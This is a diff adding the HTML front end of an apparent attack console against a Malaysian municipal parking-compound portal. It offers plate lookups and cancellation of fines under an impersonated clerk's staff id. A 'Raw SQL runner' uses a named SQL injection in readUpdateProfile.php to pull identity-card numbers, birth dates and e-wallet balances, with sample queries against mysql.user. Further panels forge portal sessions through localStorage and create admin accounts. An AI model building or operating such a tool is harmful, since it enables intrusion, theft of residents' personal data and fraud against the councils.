@@ -1,0 +1,111 @@
+<!doctype html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>PSP Console</title>
+<link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+<header>
+  <div class="brand"><span class="p">P</span> PSP Console</div>
+  <button class="btn blue sm" onclick="portalLogin('MBPP')" title="Open the portal logged in as MBPP">MBPP ↗</button>
+  <button class="btn green sm" onclick="portalLogin('MPSP')" title="Open the portal logged in as MBSP">MBSP ↗</button>
+  <button class="btn ghost sm" id="themeBtn" onclick="toggleTheme()" title="Toggle theme">🌙</button>
+</header>
+
+<nav class="tabs">
+  <button data-tab="plate" class="on" onclick="showTab('plate')">🔍 Plate</button>
+  <button data-tab="account" onclick="showTab('account')">👤 Account</button>
+  <button data-tab="tools" onclick="showTab('tools')">🛠 Tools</button>
+</nav>
+
+<main>
+
+  <!-- ================= PLATE ================= -->
+  <section id="tab-plate">
+    <div class="card">
+      <h2>Compounds by number plate</h2>
+      <div class="row">
+        <input id="plateInput" placeholder="Number plate (e.g. PQS7662)" maxlength="10" autocomplete="off" autocapitalize="characters"
+               onkeydown="if(event.key==='Enter')checkPlate()">
+        <button class="btn primary" id="plateCheck" onclick="checkPlate()">Check</button>
+      </div>
+      <details class="adv">
+        <summary>Options</summary>
+        <label class="lbl">Staff id recorded on cancel (enfocer)</label>
+        <input id="staffId" value="PSPADM5" title="14299 = the clerk who normally cancels">
+        <span class="small muted">default PSPADM5 · 14299 = normal clerk</span>
+      </details>
+    </div>
+    <div id="plateResults"></div>
+  </section>
+
+  <!-- ================= ACCOUNT ================= -->
+  <section id="tab-account" class="hide">
+    <div class="card">
+      <h2>Account by phone number</h2>
+      <div class="row">
+        <input id="phoneInput" placeholder="Phone number (e.g. 01112548272)" inputmode="tel" autocomplete="off"
+               onkeydown="if(event.key==='Enter')loadAccount()">
+        <button class="btn primary" id="accLoad" onclick="loadAccount()">Load</button>
+      </div>
+    </div>
+    <div id="accBody"></div>
+  </section>
+
+  <!-- ================= TOOLS ================= -->
+  <section id="tab-tools" class="hide">
+    <div class="card">
+      <h2>Raw SQL runner</h2>
+      <p class="small muted" style="margin-top:0">
+        Runs through the <span class="mono">readUpdateProfile.php</span> injection. Max 7 columns, payload ≤ 195 chars,
+        no ORDER BY. Results come back as nombor_telefon · nama · nombor_ic · tarikh_lahir · email · baki_ewallet · status.
+      </p>
+      <label class="lbl">SELECT statement (or just the select list)</label>
+      <textarea id="sqlText" placeholder="SELECT COUNT(*) FROM public_user   |   user,2,3,4,5,6,7 FROM mysql.user">SELECT komp_vehicle,komp_refno,komp_date,komp_status,komp_majlis,6,7 FROM parkin_compound.kompoun WHERE komp_status='01' LIMIT 10</textarea>
+      <div class="row" style="margin-top:8px">
+        <button class="btn primary" onclick="runSql()">Run</button>
+        <span id="sqlLen" class="small muted"></span>
+      </div>
+      <div id="sqlOut" style="margin-top:10px"></div>
+    </div>
+
+    <div class="card">
+      <h2>Portal session snippet</h2>
+      <p class="small muted" style="margin-top:0">Session values used by the Portal buttons (localStorage forgery on the portal origin).</p>
+      <div class="btngrid">
+        <button class="btn" onclick="showSnippet('MBPP')">Snippet MBPP</button>
+        <button class="btn" onclick="showSnippet('MPSP')">Snippet MBSP</button>
+      </div>
+      <div id="snippetOut" style="margin-top:10px"></div>
+    </div>
+
+    <div class="card">
+      <h2>Create portal admin</h2>
+      <div class="grid2">
+        <div><label class="lbl">user id (5–7 alnum)</label><input id="naId" placeholder="PSPADM2"></div>
+        <div><label class="lbl">full name</label><input id="naName" placeholder="PSP (MBPP) ADMIN SUPPORT"></div>
+        <div><label class="lbl">email</label><input id="naMail" placeholder="name@mail.com"></div>
+        <div><label class="lbl">phone</label><input id="naTel" placeholder="01199998877"></div>
+        <div><label class="lbl">department</label><input id="naDept" value="PGR"></div>
+        <div><label class="lbl">role</label>
+          <select id="naRole"><option value="99">99 admin</option><option value="5">5 enforcement</option></select>
+        </div>
+        <div><label class="lbl">majlis</label>
+          <select id="naMajlis"><option>MBPP</option><option>MPSP</option></select>
+        </div>
+      </div>
+      <div class="row" style="margin-top:10px"><button class="btn primary" onclick="createAdmin()">Create admin</button></div>
+      <div id="naOut" style="margin-top:8px"></div>
+    </div>
+  </section>
+</main>
+
+<div id="modal" onclick="if(event.target===this)closeModal()"><div class="modalbox" id="modalBox"></div></div>
+<div id="toast"></div>
+
+<script src="app.js"></script>
+</body>
+</html>
